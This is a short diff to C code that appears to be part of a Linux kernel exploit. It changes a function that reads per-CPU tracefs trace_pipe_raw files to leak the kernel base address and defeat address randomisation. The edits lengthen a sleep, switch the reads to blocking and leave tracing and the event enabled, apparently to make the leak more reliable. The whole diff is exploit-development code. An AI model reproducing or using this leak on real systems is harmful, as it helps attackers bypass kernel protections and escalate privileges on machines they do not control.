@@ -132,8 +132,8 @@ static int slide_tracefs_leak_kernel_base(void) {
   if (trace_fd >= 0) {
     close(trace_fd);
   }
-  sleep(1);
-  slide_tracefs_write(tracing_on, "0");
+  sleep(3);
+  // keep tracing_on for pipe reading
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
   uintptr_t candidate = 0;
@@ -142,7 +142,7 @@ static int slide_tracefs_leak_kernel_base(void) {
     char path[128];
     snprintf(path, sizeof(path),
              SLIDE_TRACEFS_ROOT "/per_cpu/cpu%d/trace_pipe_raw", cpu);
-    int fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
     if (fd < 0) {
       continue;
     }
@@ -156,7 +156,7 @@ static int slide_tracefs_leak_kernel_base(void) {
     }
     close(fd);
   }
-  slide_tracefs_write(event_enable, "0");
+  // keep event enabled for next attempt
   if (!found) {
     pr_error("slide tracefs worker caller not found\n");
     return 0;
